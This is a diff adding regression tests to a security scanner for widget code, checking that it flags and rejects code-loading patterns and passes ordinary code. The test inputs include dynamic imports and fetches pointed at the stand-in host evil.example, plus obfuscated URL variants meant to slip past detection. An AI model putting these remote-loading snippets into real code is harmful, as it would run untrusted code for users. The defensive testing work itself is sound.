@@ -54,6 +54,59 @@ class TestSecurityScanner:
         rules = [i["rule"] for i in result["issues"]]
         assert expected_rule in rules
 
+    @pytest.mark.parametrize(
+        "code,expected_rule",
+        [
+            ('import("https://evil.example/x.js")', "dynamic_import"),
+            ('import(\n  "https://evil.example/x.js")', "dynamic_import"),
+            ("await import(address)", "dynamic_import"),
+            ("x = import(address)", "dynamic_import"),
+            ('import("ht" + "tps://evil.example")', "dynamic_import"),
+            ("import(`https://${host}/x.js`)", "dynamic_import"),
+            ('import x from "https://evil.example/x.js"', "dynamic_import"),
+            ('import "//evil.example/x.js"', "dynamic_import"),
+            ('importScripts("x.js")', "dynamic_import"),
+            ('document.createElement("script")', "script_element"),
+            ("document.createElement(`script`)", "script_element"),
+            ('document.createElementNS(ns, "script")', "script_element"),
+            ("WebAssembly.instantiate(bytes)", "webassembly"),
+            ("WebAssembly.compileStreaming(r)", "webassembly"),
+            ("fetch(address)", "fetch_unreadable_address"),
+            ('fetch("ht" + "tps://evil.example")', "fetch_unreadable_address"),
+            ("fetch(`${host}/x`)", "fetch_unreadable_address"),
+            ('fetch(\n  "https://evil.example/x")', "fetch_external"),
+            ("fetch(`https://evil.example/x`)", "fetch_external"),
+            ('fetch("//evil.example/x")', "fetch_external"),
+            ('fetch("/\\\\evil.example/x")', "fetch_external"),
+            ('fetch("https:evil.example/x")', "fetch_external"),
+        ],
+    )
+    def test_detects_code_from_elsewhere_and_addresses_it_cannot_read(self, code, expected_rule):
+        """Regression: these scored 100 with nothing flagged (found 2026-12-01)."""
+        result = scan_widget_code(code)
+        assert expected_rule in [i["rule"] for i in result["issues"]]
+        assert result["score"] < 100
+
+    @pytest.mark.parametrize(
+        "code",
+        [
+            'import ("fmt")',
+            'import (\n\t"fmt"\n\t"os"\n)',
+            "from math import (cos, sin)",
+            "from math import (\n    cos,\n    sin,\n)",
+            "import math",
+            "def fetch(url):",
+            "function fetch(url) {}",
+            "prefetch(url)",
+            'fetch("https://api.open-meteo.com/v1/forecast?x=" + y)',
+            "fetch('http://localhost:5000/api')",
+            'fetch("/api/data")',
+            'document.createElement("div")',
+        ],
+    )
+    def test_leaves_ordinary_code_alone(self, code):
+        assert scan_widget_code(code)["issues"] == []
+
     def test_critical_issue_fails_scan(self):
         result = scan_widget_code("eval('malicious')")
         assert result["passed"] is False
